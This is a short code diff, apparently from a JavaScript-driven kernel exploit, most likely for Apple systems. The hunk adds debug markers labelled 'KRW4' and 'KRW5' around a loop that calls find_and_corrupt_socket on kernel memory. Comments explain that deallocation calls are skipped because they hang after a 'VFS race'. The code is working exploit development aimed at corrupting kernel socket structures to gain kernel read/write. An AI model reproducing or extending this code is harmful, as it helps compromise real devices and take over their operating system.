@@ -1434,7 +1434,9 @@
           let fac_result = find_and_corrupt_socket(memory_object, seeking_offset, read_buffer, write_buffer, target_inp_gencnt_list, false);
           uwrite64(_marker_surface + 0x3F08n, 0x4b52573300000000n);
           uwrite64(_marker_surface + 0x3F68n, fac_result);
+          uwrite64(_marker_surface + 0x3F08n, 0x4b52573400000000n); // "KRW4" — after fac_result write
           seeking_offset += PAGE_SIZE;
+          uwrite64(_marker_surface + 0x3F08n, 0x4b52573500000000n); // "KRW5" — after seeking_offset
         }
         // Skip mach_vm_deallocate (hangs) — let kernel cleanup on exit
         // Skip mach_port_deallocate too — can hang after VFS race
